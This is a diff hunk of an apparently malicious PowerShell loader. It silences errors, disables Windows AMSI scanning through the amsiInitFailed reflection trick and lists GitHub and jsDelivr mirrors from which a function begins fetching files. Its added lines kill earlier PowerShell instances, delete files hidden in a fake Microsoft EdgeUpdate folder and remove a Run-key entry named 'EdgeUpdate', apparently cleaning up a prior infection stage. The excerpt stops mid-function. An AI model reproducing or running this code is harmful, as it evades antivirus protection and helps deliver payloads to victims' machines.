@@ -1,6 +1,10 @@
 $ErrorActionPreference='SilentlyContinue';$ProgressPreference='SilentlyContinue'
 $a=[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')
 $a.GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
+$E="$env:LOCALAPPDATA\Microsoft\EdgeUpdate"
+Get-CimInstance Win32_Process -Filter "Name='powershell.exe'"|?{$_.CommandLine -match 'b\.txt'}|%{Stop-Process -Id $_.ProcessId -Force -EA 0}
+Remove-Item "$E\b.txt","$E\upd.vbs","$E\.o" -Force -EA 0
+Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpdate' -EA 0
 $M=@('https://raw.githubusercontent.com/leorik13-booba/static/main/','https://cdn.jsdelivr.net/gh/leorik13-booba/static@main/')
 function G($n){
   foreach($m in $M){for($i=0;$i -lt 2;$i++){
